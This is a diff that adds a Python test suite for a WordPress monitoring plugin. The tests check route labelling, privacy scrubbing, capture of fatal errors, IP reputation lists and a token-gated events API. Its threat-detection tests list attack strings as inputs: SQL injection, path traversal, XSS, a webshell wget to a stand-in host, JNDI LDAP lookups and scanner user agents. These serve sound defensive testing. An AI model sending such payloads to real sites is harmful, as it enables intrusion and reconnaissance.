@@ -1,0 +1,1205 @@
+"""Tests of the plugin on a real WordPress. To be run by tests/run.sh."""
+import concurrent.futures
+import hashlib
+import json
+import pathlib
+import re
+import secrets
+import subprocess
+import sys
+import tempfile
+import time
+import unittest
+import urllib.parse
+
+from bench import HERE, SLUG, TABLE, URL, Browser, add_rows, compose, count_rows, events, last_id, lock, php, shell, sql, timed, wp
+
+PULL = f"/wp-json/{SLUG}/v1/events"
+SETTINGS = f"/wp-admin/options-general.php?page={SLUG}"
+UPLOADS = f"wp-content/uploads/{SLUG}"
+IP_FILE = f"{UPLOADS}/reputation.bin"
+DAY = 86400
+BASE_FIELDS = {"schema_version", "@timestamp", "event_name", "method", "route", "status", "duration_ms", "db_queries", "memory_peak_mb", "fatal"}
+OTHER_FIELDS = {"fatal_type", "fatal_class", "fatal_file", "fatal_line", "threat", "ip_reputation", "attempts"}
+OUR_OPTIONS = "SELECT option_name, option_value FROM wp_options WHERE option_name LIKE '%centobs%'"
+visit = Browser()
+
+
+def recorded(path, *a, browser=visit, **k):
+    """Makes one request; returns (status, the event it recorded)."""
+    before = last_id()
+    code = browser(path, *a, **k)[0]
+    found = events(before)
+    assert len(found) == 1, f"{path}: {len(found)} event(s) instead of one"
+    return code, found[0]
+
+
+def set_token():
+    token = "centobs_" + secrets.token_urlsafe(32)
+    wp("option", "update", "centobs_fingerprint", hashlib.sha256(token.encode()).hexdigest())
+    return token
+
+
+def pull(token, after=0, limit=5000, stream="", header="X-Centobs-Token", **more):
+    q = urllib.parse.urlencode({"after": after, "limit": limit, "stream": stream, **more})
+    return visit(f"{PULL}?{q}", headers={header: f"Bearer {token}" if header == "Authorization" else token})
+
+
+def set_max_rows(value):
+    wp("config", "set", "CENTOBS_MAX_ROWS", value, "--raw")
+    time.sleep(3)  # PHP keeps the previous wp-config.php in memory for 2 seconds.
+
+
+def scheduled():
+    return wp("cron", "event", "list", "--fields=hook,recurrence", "--format=csv")
+
+
+class Routes(unittest.TestCase):
+    def test_models(self):
+        cases = [
+            ("/", "front"), ("/hello-world/", "page:post"), ("/sample-page/", "page:page"),
+            ("/confidential-slug-book/", "404"), ("/book/confidential-slug-book/", "page:book"),
+            ("/book/", "archive"), ("/category/uncategorized/", "archive"),
+            ("/?s=confidential-word", "search"), ("/feed/", "feed"), ("/confidential-address/", "404"),
+            ("/robots.txt", "robots"), ("/wp-sitemap.xml", "sitemap"),
+            ("/wp-login.php", "login"), ("/wp-admin/admin-ajax.php?action=test", "ajax"),
+            ("/wp-cron.php", "cron"), ("/xmlrpc.php", "xmlrpc"),
+            ("/wp-json/", "rest:/"), ("/wp-json/wp/v2/posts/1", "rest:/wp/v2/posts/{id}"),
+            ("/?rest_route=/wp/v2/posts/1", "rest:/wp/v2/posts/{id}"),
+            ("/wp-json/neighbour/v1/item/12/abc", "rest:/neighbour/v1/{...}"),
+            ("/wp-json/neighbour/v1/closed/12", "rest:/neighbour/v1/{...}"),
+            ("/wp-json/neighbour/v1/hook/9f8e7d6c5b4a39281706abcdef", "rest:/neighbour/v1/{...}"),
+            ("/wp-json/neighbour/v1/internal", "rest:/neighbour/v1/{...}"),
+            ("/wp-json/neighbour/v1", "rest:/neighbour/v1"), ("/wp-json/hook-9f8e7d6c5b/v1/jane-doe", "rest:/{redacted}/v1/{...}"),
+            ("/wp-json/no/such/route", "rest:unknown"),
+        ]
+        for path, expected in cases:
+            with self.subTest(path):
+                self.assertEqual(recorded(path)[1]["route"], expected)
+
+    def test_foreign_routes_in_the_core_namespace(self):
+        for path, expected in (("clients/jane-doe", "/{...}"), ("zzsecret/jane", "/{...}"), ("books", "/books"), ("categories/1", "/categories/{id}"),
+                               ("types", "/types"), ("", ""), ("users/1", "/users/{id}")):
+            with self.subTest(path):
+                self.assertEqual(recorded(f"/wp-json/wp/v2/{path}".rstrip("/"))[1]["route"], "rest:/wp/v2" + expected)
+
+    def test_every_core_route_keeps_its_model(self):
+        hidden = json.loads(php("""
+            wp_set_current_user( 1 );
+            $core = array_filter( array_keys( rest_get_server()->get_routes() ), fn( $r ) => preg_match( '#^/(wp|oembed|wp-[a-z-]+)/v?[0-9.]+/#', $r ) );
+            echo wp_json_encode( array_values( array_filter( $core, fn( $r ) => str_contains( rest_route_model( $r ), '{...}' ) ) ) );"""))
+        self.assertEqual([r for r in hidden if "jane" not in r], [])
+
+    def test_trusted_namespace(self):
+        item, hook = "/wp-json/neighbour/v1/item/12/abc", "/wp-json/neighbour/v1/hook/9f8e7d6c5b4a39281706abcdef"
+        self.assertEqual(recorded(item, headers={"X-Test-Trust": "1"})[1]["route"], "rest:/neighbour/v1/item/{id}/{name}")
+        self.assertEqual(recorded(hook, headers={"X-Test-Trust": "1"})[1]["route"], "rest:/neighbour/v1/hook/{redacted}")
+        # A broken filter does not break the page and reveals nothing.
+        code, e = recorded(item, headers={"X-Test-Broken-Filter": "1"})
+        self.assertEqual((code, e["route"]), (200, "rest:/neighbour/v1/{...}"))
+
+    def test_hidden_namespace_name(self):
+        for name, expected in (("client-a", "/client-a/{...}"), ("", "/{redacted}/{...}"), ("jane@example.com", "/{redacted}/{...}")):
+            self.assertEqual(recorded("/wp-json/neighbour/v1/item/12/abc", headers={"X-Test-Name": name})[1]["route"], "rest:" + expected)
+        self.assertEqual(recorded("/wp-json/wp/v2/posts/1", headers={"X-Test-Name": "x"})[1]["route"], "rest:/wp/v2/posts/{id}")
+
+    def test_admin(self):
+        self.assertEqual(recorded("/wp-admin/options-general.php", browser=Browser().log_in("test-admin"))[1]["route"], "admin")
+
+    def test_content_of_an_event(self):
+        code, e = recorded("/hello-world/")
+        self.assertEqual(set(e), BASE_FIELDS)
+        self.assertRegex(e["@timestamp"], r"^\d{4}-\d\d-\d\dT\d\d:\d\d:\d\d\.\d{3}Z$")
+        self.assertEqual((e["schema_version"], e["event_name"], e["method"], e["status"], e["fatal"]), (1, "request", "GET", code, False))
+        self.assertTrue(0 < e["duration_ms"] < 60000 and e["db_queries"] > 0 and e["memory_peak_mb"] > 0)
+
+    def test_method_and_status(self):
+        self.assertEqual(recorded("/hello-world/", method="HEAD")[1]["method"], "HEAD")
+        code, e = recorded("/absent/")
+        self.assertEqual((code, e["status"]), (404, 404))
+        self.assertEqual(recorded("/", method="JANEDOE")[1]["method"], "OTHER")
+
+    def test_wp_cli_is_not_recorded(self):
+        before = last_id()
+        wp("option", "get", "home")
+        self.assertEqual(events(before), [])
+
+
+class Privacy(unittest.TestCase):
+    MARKS = ["jane.doe", "example.com", "very-secret-token", "203.0.113.77", "2001:db8::7", "spy-browser", "referrer.example",
+             "secret-message", "confidential", "cookie-value", "test_absent_function"]
+
+    def test_no_sensitive_value_in_the_database(self):
+        q = "?email=jane.doe@example.com&token=very-secret-token&ip=203.0.113.77"
+        headers = {"X-Forwarded-For": "203.0.113.77", "Forwarded": "for=2001:db8::7", "User-Agent": "spy-browser",
+                   "Referer": "https://referrer.example/?t=very-secret-token", "Cookie": "c=cookie-value",
+                   "Authorization": "Bearer very-secret-token", "X-Centobs-Token": "very-secret-token"}
+        before = last_id()
+        for path in ["/", "/jane.doe@example.com/very-secret-token/", "/hello-world/", "/wp-json/wp/v2/posts/1",
+                     "/wp-json/jane.doe/very-secret-token", "/wp-json/neighbour/v1/item/7/a-confidential",
+                     "/wp-admin/admin-ajax.php", "/wp-login.php", PULL]:
+            visit(path + q, headers=headers)
+            visit(path + q, {"email": "jane.doe@example.com", "pwd": "very-secret-token",
+                             "log": "jane.doe", "s": "confidential-word", "action": "very-secret-token"}, headers)
+        visit("/?s=confidential-word+jane.doe@example.com", headers=headers)
+        for error in ("test_exception", "test_missing_function", "test_late"):
+            visit(f"/?{error}=very-secret-token", headers=headers)
+        found = events(before)
+        self.assertGreaterEqual(len(found), 20)
+        self.assertLessEqual(set().union(*found), BASE_FIELDS | OTHER_FIELDS)
+        content = sql(f"SELECT data FROM {TABLE}") + sql(OUR_OPTIONS)
+        for mark in self.MARKS:
+            self.assertNotIn(mark, content)
+
+
+class FatalErrors(unittest.TestCase):
+    def test_exception_in_another_plugin(self):
+        code, e = recorded("/?test_exception=1")
+        self.assertEqual((code, e["status"], e["fatal"]), (500, 500, True))
+        self.assertEqual((e["fatal_type"], e["fatal_class"], e["fatal_file"]), ("E_ERROR", "DomainException", "plugins/neighbour-plugin/neighbour-plugin.php"))
+        self.assertIsInstance(e["fatal_line"], int)
+
+    def test_exception_that_shows_its_message(self):
+        for message in ("jdoe@example.com not found", "SECRET_abcdef123: refused", "password123 invalid", "WP_Query: no", "test_function: x"):
+            e = recorded("/?test_talkative=" + urllib.parse.quote(message))[1]
+            self.assertTrue(e["fatal"])
+            self.assertNotIn("fatal_class", e)
+
+    def test_missing_function(self):
+        self.assertEqual(recorded("/?test_missing_function=1")[1]["fatal_class"], "Error")
+
+    def test_error_during_a_transaction(self):
+        # Without care, MySQL would also cancel our row along with the unfinished work.
+        self.assertEqual(recorded("/?test_transaction=1")[1]["fatal_class"], "LogicException")
+        self.assertEqual(sql("SELECT COUNT(*) FROM wp_options WHERE option_name = 'test_unfinished'"), "0")
+
+    def test_other_plugins_still_see_the_error(self):
+        order = json.loads(wp("option", "get", "active_plugins", "--format=json"))
+        self.assertLess(order.index(f"{SLUG}/{SLUG}.php"), order.index("zz-error-reader.php"))
+        old = f"mkdir -p {UPLOADS} && touch -d @{int(time.time()) - 61} {UPLOADS}/pause"
+        cases = {
+            "no marker": ("true", ""),
+            "temporary folder forbidden": ("true", "&test_basedir=1"),
+            "paused": (f"mkdir -p {UPLOADS} && touch {UPLOADS}/pause", ""),
+            "end of pause": (old, ""),
+            "end of pause, protected folder": (f"{old} && chmod 555 {UPLOADS}", ""),
+            "unreadable lists": (f"mkdir -p {UPLOADS} && touch {IP_FILE} && chmod 000 {IP_FILE}", ""),
+            "invalid address": ("true", ""),
+        }
+        reset = f"chmod -R u+rwX {UPLOADS} 2>/dev/null; rm -rf {UPLOADS}"
+        wp("option", "update", "centobs_ip_lists_enabled", "1")
+        try:
+            for name, (prepare, more) in cases.items():
+                with self.subTest(name):
+                    shell(f"{reset}; {prepare}")
+                    headers = {"X-Test-Ip": "anything" if name == "invalid address" else "45.10.0.1"}
+                    self.assertIn("last=1:Uncaught DomainException", visit("/?test_reader=1&test_exception=1" + more, headers=headers)[2])
+                    # Without an error, none is made up.
+                    self.assertIn("last=none", visit("/wp-json/no/such/route?test_reader=1" + more, headers=headers)[2])
+        finally:
+            shell(reset)
+            wp("option", "update", "centobs_ip_lists_enabled", "0")
+
+    def test_error_visible_when_the_table_is_locked_or_missing(self):
+        path = "/?test_reader=1&test_exception=1"
+        try:
+            with lock(f"{TABLE} READ"):
+                self.assertIn("last=1:Uncaught DomainException", visit(path)[2])
+        finally:
+            shell(f"rm -f {UPLOADS}/pause")
+        sql(f"RENAME TABLE {TABLE} TO set_aside")
+        try:
+            self.assertIn("last=1:Uncaught DomainException", visit(path)[2])
+        finally:
+            sql(f"RENAME TABLE set_aside TO {TABLE}")
+
+    def test_memory_exhausted(self):
+        e = recorded("/?test_memory=1")[1]
+        self.assertTrue(e["fatal"])
+        self.assertNotIn("fatal_class", e)
+
+    def test_error_hidden_by_a_late_warning(self):
+        e = recorded("/?test_late=1")[1]
+        self.assertEqual((e["fatal"], e.get("fatal_class"), e["route"]), (True, "RuntimeException", "front"))
+
+
+class Threats(unittest.TestCase):
+    BROWSER = {"User-Agent": "Mozilla/5.0 (X11; Linux x86_64) Firefox/140.0"}
+
+    def test_categories(self):
+        cases = [
+            ("/?id=1%20UNION%20ALL%20SELECT%201,2", "sql_injection"), ("/?id=1+union+select+user", "sql_injection"),
+            ("/?id=1%2527%2520or%25201%253D1", "sql_injection"), ("/?s=%27+UNION+ALL+SELECT+1,2--+-", "sql_injection"),
+            ("/?s='+or+'a'='a'--", "sql_injection"),
+            ("/?f=../../../etc/passwd", "path_traversal"), ("/?f=..%252f..%252f..%252fetc%252fpasswd", "path_traversal"),
+            ("/?f=..%c0%af..%c0%afetc", "path_traversal"), ("/?f=C:/Windows/win.ini", "path_traversal"), ("/?f=..%5c..%5cx", "path_traversal"),
+            ("/?q=%3Cscript%3Ealert(1)%3C/script%3E", "xss"), ("/?q=%3Cimg%20src=x%20onerror=alert(1)%3E", "xss"),
+            ("/?c=whoami", "webshell"), ("/?c=wget+http://x.example/a", "webshell"), ("/wso.php", "webshell"),
+            ("/?x=${jndi:ldap://x.example/a}", "jndi"), ("/?x=$%7Bjndi:ldap://x.example/a%7D", "jndi"),
+            ("/?n={{7*7}}", "code_injection"), ("/?n=%24%7B%40java.lang.Runtime%7D", "code_injection"),
+            ("/.git/config", "enumeration"), ("/.env", "enumeration"), ("/wp-config.php.bak", "enumeration"),
+            ("/?author=1", "enumeration"), ("/wp-json/wp/v2/users", "enumeration"),
+        ]
+        for path, expected in cases:
+            with self.subTest(path):
+                self.assertEqual(recorded(path)[1].get("threat"), expected)
+
+    def test_scanners(self):
+        for agent in ("sqlmap/1.8#stable", "Mozilla/5.0 (Nikto/2.5)", "WPScan v3.8", "Fuzz Faster U Fool v2"):
+            self.assertEqual(recorded("/hello-world/", headers={"User-Agent": agent})[1].get("threat"), "scanner")
+
+    def test_patterns_alone(self):
+        shell("cat > /tmp/threat-cases.php", stdin=(HERE / "threat-cases.php").read_text())
+        for jit in (0, 1):
+            out = compose("exec", "-T", "cli", "php", "-d", f"pcre.jit={jit}", "/tmp/threat-cases.php",
+                          f"/var/www/html/wp-content/plugins/{SLUG}/includes/threats.php", check=False)
+            self.assertTrue(out.endswith("all good"), out[-1500:])
+
+    def test_can_be_turned_off(self):
+        try:
+            wp("option", "update", "centobs_detect_threats", "0")
+            self.assertNotIn("threat", recorded("/.env")[1])
+        finally:
+            wp("option", "update", "centobs_detect_threats", "1")
+        self.assertEqual(recorded("/.env")[1]["threat"], "enumeration")
+
+    def test_ordinary_visits(self):
+        for path in ("/", "/hello-world/", "/?s=python+tutorial", "/?s=select+a+union+member", "/wp-json/wp/v2/posts/1", "/wp-json/wp/v2/users/1",
+                     "/?utm_source=letter&utm_medium=email", "/wp-login.php?redirect_to=http%3A%2F%2F127.0.0.1%2Fwp-admin%2F&reauth=1",
+                     "/environment/", "/?q=wget+tutorial", "/?query=whoami", "/?term=union+all+select", "/?c=id", "/?utm_source=${src}",
+                     "/wp-login.php?redirect_to=http%3A%2F%2F127.0.0.1%2Fwp-admin%2Fedit.php%3Fauthor%3D1"):
+            with self.subTest(path):
+                self.assertNotIn("threat", recorded(path, headers=self.BROWSER)[1])
+
+    def test_author_address_with_plain_permalinks(self):
+        wp("option", "update", "permalink_structure", "")
+        try:
+            self.assertNotIn("threat", recorded("/?author=1", headers=self.BROWSER)[1])
+        finally:
+            wp("option", "update", "permalink_structure", "/%postname%/")
+
+    def test_administrator_listing_accounts(self):
+        self.assertNotIn("threat", recorded("/wp-admin/edit.php?author=1", browser=Browser().log_in("test-admin"))[1])
+
+    def test_huge_address(self):
+        seconds, (code, _) = timed(recorded, "/?a=" + "%3Cimg%20" * 700)
+        self.assertEqual(code, 200)
+        self.assertLess(seconds, 5)
+
+
+def set_ip_lists(ipsum=None, drop4=None, drop6=None, filler=12000):
+    """Puts local lists in place and updates; returns the result."""
+    scores = (("45.10.0.1", 5), ("45.10.0.2", 3), ("45.10.0.3", 2), ("45.10.0.4", 1), ("10.1.2.3", 9))
+    text = "# IPsum\n" + "".join(f"{ip}\t{n}\n" for ip, n in scores) + "".join(f"46.{i >> 8}.{i & 255}.9\t1\n" for i in range(filler))
+    meta = '{"type":"metadata","timestamp":1798378004,"size":1,"records":%d,"copyright":"(c) 2026 The Spamhaus Project SLU"}\n'
+    v4 = ["45.20.0.0/16"] + [f"47.{i >> 8}.{i & 255}.0/24" for i in range(700)]
+    v6 = ["2a0e:1234::/32"] + [f"2a0f:{i:x}::/48" for i in range(1, 40)]
+    drop = lambda ranges: "".join('{"cidr":"%s","sblid":"SBL1","rir":"x"}\n' % c for c in ranges) + meta % len(ranges)
+    files = {"ipsum.txt": text if ipsum is None else ipsum, "drop_v4.json": drop(v4) if drop4 is None else drop4,
+             "drop_v6.json": drop(v6) if drop6 is None else drop6}
+    for name, content in files.items():
+        shell(f"mkdir -p wp-content/test-lists && cat > wp-content/test-lists/{name}", stdin=content)
+    return php("set_ip_lists_enabled( true ); echo update_ip_lists( true );")
+
+
+class IpLists(unittest.TestCase):
+    def setUp(self):
+        self.assertEqual(set_ip_lists(), "ok")
+
+    @classmethod
+    def tearDownClass(cls):
+        php("set_ip_lists_enabled( false );")
+
+    def reputation(self, ip, **headers):
+        return recorded("/hello-world/", headers={"X-Test-Ip": ip, **headers})[1].get("ip_reputation")
+
+    def update(self, prepare="true"):
+        """Prepares, forces an update, and returns (result, requests made)."""
+        shell(f"rm -f wp-content/test-lists/log; {prepare}")
+        result = php("echo update_ip_lists( true );")
+        return result, [json.loads(line) for line in shell("cat wp-content/test-lists/log").splitlines()]
+
+    def test_levels(self):
+        for ip, expected in [("45.10.0.1", "malicious"), ("45.10.0.2", "malicious"), ("45.10.0.3", "suspicious"),
+                             ("45.10.0.4", "suspicious"), ("45.10.0.5", None), ("45.20.0.0", "malicious"),
+                             ("45.20.255.255", "malicious"), ("45.21.0.0", None), ("45.19.255.255", None),
+                             ("2a0e:1234::1", "malicious"), ("2a0e:1235::1", None), ("::ffff:45.10.0.1", "malicious"),
+                             ("10.1.2.3", None), ("0.0.0.0", None), ("255.255.255.255", None), ("anything", None)]:
+            with self.subTest(ip):
+                self.assertEqual(self.reputation(ip), expected)
+
+    def test_only_the_address_of_the_connection_counts(self):
+        forged = {"X-Forwarded-For": "45.10.0.1", "X-Real-Ip": "45.10.0.1", "Client-Ip": "45.10.0.1", "Forwarded": "for=45.10.0.1"}
+        self.assertIsNone(self.reputation("45.10.0.5", **forged))
+
+    def test_address_never_stored(self):
+        self.reputation("45.10.0.1")
+        visit("/wp-login.php", {"log": "jane.doe", "pwd": "x"}, {"X-Test-Ip": "45.10.0.1"})
+        content = sql(f"SELECT data FROM {TABLE}") + sql(OUR_OPTIONS)
+        self.assertNotIn("45.10.0", content)
+        self.assertNotIn("jane", content)
+
+    def test_failed_login(self):
+        before = last_id()
+        visit("/wp-login.php", {"log": "jane.doe", "pwd": "x"}, {"X-Test-Ip": "45.10.0.3"})
+        found = {e.pop("event_name"): e for e in events(before)}
+        self.assertEqual(set(found), {"request", "login_failed"})
+        self.assertRegex(found["login_failed"].pop("@timestamp"), r"Z$")
+        self.assertEqual(found["login_failed"], {"schema_version": 1, "route": "login", "attempts": 1, "ip_reputation": "suspicious"})
+
+    def test_conditional_request(self):
+        shell(f"touch -d @{int(time.time()) - 3 * DAY} {IP_FILE}")
+        result, requests = self.update()
+        self.assertEqual((result, [r[1] for r in requests]), ("ok", [304] * 3))
+        self.assertGreater(int(shell(f"stat -c %Y {IP_FILE}")), time.time() - 60)
+        self.assertEqual(self.reputation("45.10.0.1"), "malicious")
+        # A single list changes: the two others come from the file already there.
+        result, requests = self.update("sed -i 's/^45.10.0.1\t.*/45.10.0.9\t9/' wp-content/test-lists/ipsum.txt")
+        self.assertEqual((result, [r[1] for r in requests]), ("ok", [200, 304, 304]))
+        self.assertEqual([self.reputation(ip) for ip in ("45.10.0.1", "45.10.0.9", "45.20.0.1", "2a0e:1234::1")],
+                         [None, "malicious", "malicious", "malicious"])
+        # Without a usable file, everything is asked for again.
+        self.assertEqual([r[1] for r in self.update(f"echo x > {IP_FILE}")[1]], [200] * 3)
+
+    def test_what_is_sent_and_accepted(self):
+        for name, _, redirects, limit, agent in self.update()[1]:
+            self.assertEqual((redirects, agent), (0, SLUG))
+            self.assertLessEqual(limit, 8 * 2**20 if name == "ipsum.txt" else 2**20)
+        result = self.update(f"rm {IP_FILE}; touch wp-content/test-lists/redirect")[0]
+        shell("rm wp-content/test-lists/redirect")
+        self.assertEqual(result, "ipsum: download_failed")
+        self.assertEqual(set_ip_lists(drop4="\n" * (2 * 2**20)), "drop4: too_large")
+
+    def test_memory_for_a_hostile_list(self):
+        shell("yes '1.1.1.1\t1' | head -c 7000000 > wp-content/test-lists/ipsum.txt")
+        peak = php("ini_set( 'memory_limit', '128M' ); $a = memory_get_usage(); update_ip_lists( true ); echo ( memory_get_peak_usage() - $a ) / 1048576;")
+        self.assertLess(float(peak), 40)
+
+    def test_wrong_lists_refused(self):
+        before = shell(f"sha256sum {IP_FILE}")
+        wide = "".join('{"cidr":"%d.0.0.0/2"}\n' % (64 * (i % 4)) for i in range(700)) + '{"type":"metadata","records":700,"timestamp":1}\n'
+        half = "".join(f"46.0.{i >> 8}.{i & 255}\t{'x' if i % 2 else 1}\n" for i in range(24000))
+        for name, (lists, expected) in {
+            "html": ({"ipsum": "<html>broken</html>"}, "ipsum: unexpected_content"), "empty": ({"ipsum": ""}, "ipsum: too_short"),
+            "short": ({"filler": 100}, "ipsum: too_short"), "half wrong": ({"ipsum": half}, "ipsum: unexpected_content"),
+            "no metadata": ({"drop4": '{"cidr":"45.0.0.0/24"}\n' * 700}, "drop4: incomplete"),
+            "cut": ({"drop4": '{"cidr":"45.0.0.0/8"}\n{"type":"metadata","records":999,"timestamp":1}\n'}, "drop4: incomplete"),
+            "huge ranges": ({"drop4": wide}, "drop4: unexpected_content"), "drop6 html": ({"drop6": "<html>"}, "drop6: unexpected_content"),
+        }.items():
+            with self.subTest(name):
+                self.assertEqual(set_ip_lists(**lists), expected)
+                self.assertEqual(shell(f"sha256sum {IP_FILE}"), before)
+        self.assertEqual(shell(f"ls -A {UPLOADS}"), ".htaccess\nindex.html\nreputation.bin")
+        self.assertEqual(self.reputation("45.10.0.1"), "malicious")
+
+    def test_delay_after_failures(self):
+        read = lambda: json.loads(wp("option", "get", "centobs_ip_lists", "--format=json"))
+        shell("rm wp-content/test-lists/ipsum.txt")
+        for n, hours in enumerate((1, 3, 9, 23), 1):
+            php("update_ip_lists( true );")
+            self.assertEqual(read()["failures"], n)
+            self.assertLessEqual(int(php("echo wp_next_scheduled( 'centobs_update_ip_lists' ) - time();")), hours * 3600 + 5)
+            self.assertEqual(php(f"echo ip_lists_delay( {n} );"), str(hours * 3600))
+            self.assertEqual(php("echo update_ip_lists();"), "too_early")
+        # When its time comes, the new try happens, without waiting for the next day.
+        php("$o = get_option( 'centobs_ip_lists' ); $o['failures'] = 1; $o['tried'] -= 3601; update_option( 'centobs_ip_lists', $o );")
+        self.assertEqual(php("echo update_ip_lists();"), "ipsum: download_failed")
+        self.assertIn("ipsum: download failed", Browser().log_in("test-admin")(SETTINGS)[2])
+        self.assertEqual(set_ip_lists(), "ok")
+        self.assertEqual(read()["failures"], 0)
+
+    def test_clock_set_back(self):
+        php(f"$o = get_option( 'centobs_ip_lists' ); $o['tried'] = time() + {365 * DAY}; update_option( 'centobs_ip_lists', $o );")
+        self.assertEqual(php("echo update_ip_lists();"), "ok")
+        shell(f"touch -d @{int(time.time()) + 30 * DAY} {IP_FILE}")
+        self.assertIsNone(self.reputation("45.10.0.1"))
+
+    def test_off_by_default(self):
+        php("set_ip_lists_enabled( false );")
+        self.assertNotIn("centobs_update_ip_lists", scheduled())
+        self.assertEqual(shell(f"ls {IP_FILE} 2>/dev/null || echo gone"), "gone")
+        self.assertIsNone(self.reputation("45.10.0.1"))
+        self.assertEqual(php("echo update_ip_lists( true );"), "disabled")
+        wp("option", "delete", "centobs_ip_lists_enabled")
+        self.assertEqual(php("echo update_ip_lists( true );"), "disabled")
+
+    def test_random_hour(self):
+        delays = json.loads(php("""
+            $d = array();
+            for ( $i = 0; $i < 8; $i++ ) {
+                set_ip_lists_enabled( false ); set_ip_lists_enabled( true );
+                foreach ( _get_cron_array() as $time => $hooks ) { foreach ( $hooks['centobs_update_ip_lists'] ?? array() as $e ) { if ( $e['schedule'] ) { $d[] = $time - time(); } } }
+            }
+            echo wp_json_encode( $d );"""))
+        self.assertEqual(len(delays), 8)
+        self.assertGreater(len({d // 60 for d in delays}), 3)
+        self.assertTrue(all(3000 < d <= DAY for d in delays))
+
+    def test_one_download_a_day(self):
+        count = lambda: int(shell("cat wp-content/test-lists/log 2>/dev/null | wc -l"))
+        self.assertIn("centobs_update_ip_lists", scheduled())
+        n = count()
+        wp("cron", "event", "run", "centobs_update_ip_lists")
+        self.assertEqual(count(), n)
+        php("$o = get_option( 'centobs_ip_lists' ); $o['tried'] -= DAY_IN_SECONDS; update_option( 'centobs_ip_lists', $o );")
+        wp("cron", "event", "run", "centobs_update_ip_lists")
+        self.assertEqual(count(), n + 3)
+
+    def test_uploads_folder_moved(self):
+        wp("option", "update", "upload_path", "wp-content/moved")
+        try:
+            self.assertEqual(set_ip_lists(), "ok")
+            shell(f"test -f wp-content/moved/{SLUG}/reputation.bin")
+            self.assertEqual(self.reputation("45.10.0.1"), "malicious")
+        finally:
+            wp("option", "update", "upload_path", "")
+            shell("rm -rf wp-content/moved")
+
+    def test_database_hangs_up_during_the_download(self):
+        # A download can outlast the patience of MySQL: the result must be saved all the same.
+        php("""
+            add_filter( 'pre_http_request', function ( $r ) { $GLOBALS['wpdb']->query( 'SET SESSION wait_timeout = 1' ); sleep( 2 ); return $r; }, 99 );
+            delete_option( 'centobs_ip_lists' );
+            update_ip_lists( true );""")
+        self.assertEqual(json.loads(wp("option", "get", "centobs_ip_lists", "--format=json")).get("result"), "ok")
+
+    def test_file_damaged_expired_or_missing(self):
+        for name, command in {"cut": f"head -c 5000 {IP_FILE} > x && cat x > {IP_FILE} && rm x", "anything": f"echo zzzz > {IP_FILE}",
+                              "empty": f": > {IP_FILE}", "missing": f"rm {IP_FILE}"}.items():
+            with self.subTest(name):
+                set_ip_lists()
+                shell(command)
+                self.assertIsNone(self.reputation("45.20.0.1"))
+        set_ip_lists()
+        shell(f"touch -d @{int(time.time()) - 8 * DAY} {IP_FILE}")
+        self.assertIsNone(self.reputation("45.10.0.1"))
+
+    def test_fast_search(self):
+        ms = float(php("""
+            $t = array();
+            for ( $i = 0; $i < 500; $i++ ) { $d = hrtime( true ); ip_reputation( "46.10.$i.9" ); $t[] = hrtime( true ) - $d; }
+            sort( $t ); echo $t[250] / 1e6;"""))
+        self.assertLess(ms, 0.5)
+
+    def test_credit_and_date_shown(self):
+        page = Browser().log_in("test-admin")(SETTINGS)[2]
+        for text in ("(c) 2026 The Spamhaus Project SLU", "December 27, 2026", "https://www.spamhaus.org/drop/terms/", "IPsum"):
+            self.assertIn(text, page)
+
+
+class RealDownload(unittest.TestCase):
+    """The other list tests replace the HTTP layer. This one goes through the real one, against a local server."""
+
+    ROUTER = """<?php
+$path = parse_url( $_SERVER['REQUEST_URI'], PHP_URL_PATH );
+if ( '/moved' === $path ) { header( 'Location: /list', true, 302 ); return; }
+header( 'ETag: "v1"' );
+if ( '"v1"' === ( $_SERVER['HTTP_IF_NONE_MATCH'] ?? '' ) ) { http_response_code( 304 ); return; }
+echo str_repeat( 'x', '/big' === $path ? 3000000 : 1000 );
+"""
+
+    def download(self, path, etag="", size=100000):
+        return php(f"""
+            add_filter( 'http_request_host_is_external', '__return_true' );
+            $file = get_temp_dir() . 'list.tmp';
+            try {{
+                $r = download_list( array( 'url' => 'http://127.0.0.1:8080{path}', 'bytes' => {size} ), $file, '{etag}' );
+                echo null === $r ? 'unchanged' : $r . ' ' . filesize( $file );
+            }} catch ( \\DomainException $e ) {{ echo $e->getMessage(), ' ', is_file( $file ) ? filesize( $file ) : 0; }}
+            @unlink( $file );""")
+
+    def test_etag_redirect_and_size_limit(self):
+        shell("cat > /tmp/router.php", stdin=self.ROUTER)
+        compose("exec", "-d", "cli", "php", "-S", "127.0.0.1:8080", "/tmp/router.php")
+        self.addCleanup(shell, "pkill -f router.php", check=False)
+        time.sleep(1)
+        self.assertEqual(self.download("/list"), '"v1" 1000')
+        self.assertEqual(self.download("/list", etag='"v1"'), "unchanged")
+        self.assertIn("download_failed", self.download("/moved"))
+        message, size = self.download("/big").rsplit(" ", 1)
+        self.assertEqual(message, "too_large")
+        self.assertLessEqual(int(size), 100001)
+
+
+class Pull(unittest.TestCase):
+    def setUp(self):
+        self.token = set_token()
+
+    def test_same_404_as_a_missing_route(self):
+        other = visit(f"/wp-json/{SLUG}/v1/other")
+        for headers in ({}, {"X-Centobs-Token": "wrong"}, {"Authorization": "Bearer wrong"}, {"Authorization": "Basic YTpi"}):
+            code, _, body = visit(PULL, headers=headers)
+            self.assertEqual((code, body), (404, other[2]))
+        self.assertNotIn(SLUG, visit("/wp-json/")[2])
+        # Headers included: nothing gives the route away.
+        clean = lambda r: (r[0], sorted((n, v) for n, v in r[1].items() if n != "Date"), r[2])
+        wrong = "centobs_" + "f" * 43
+        before, saved = last_id(), sql(OUR_OPTIONS)
+        self.assertEqual(clean(pull(wrong)), clean(visit(f"/wp-json/{SLUG}/v1/other", headers={"X-Centobs-Token": wrong})))
+        self.assertEqual([e["route"] for e in events(before)], ["rest:unknown"] * 2)
+        self.assertEqual(sql(OUR_OPTIONS), saved)  # A stranger causes no write to the options.
+
+    def test_closed_without_a_fingerprint(self):
+        wp("option", "delete", "centobs_fingerprint")
+        for token in (self.token, "", hashlib.sha256(b"").hexdigest()):
+            self.assertEqual(pull(token)[0], 404)
+
+    def test_exact_form_of_the_token(self):
+        for token in ("x" * 43, "centobs_short", "centobs_" + "a" * 44, "other_" + "a" * 43, "centobs_" + "a" * 42 + "!"):
+            wp("option", "update", "centobs_fingerprint", hashlib.sha256(token.encode()).hexdigest())
+            for header in ("X-Centobs-Token", "Authorization"):
+                self.assertEqual(pull(token, header=header)[0], 404)
+
+    def test_read_only(self):
+        for method in ("POST", "PUT", "DELETE"):
+            self.assertEqual(visit(PULL, b"", {"X-Centobs-Token": self.token}, method)[0], 404)
+
+    def test_ndjson_and_cursor(self):
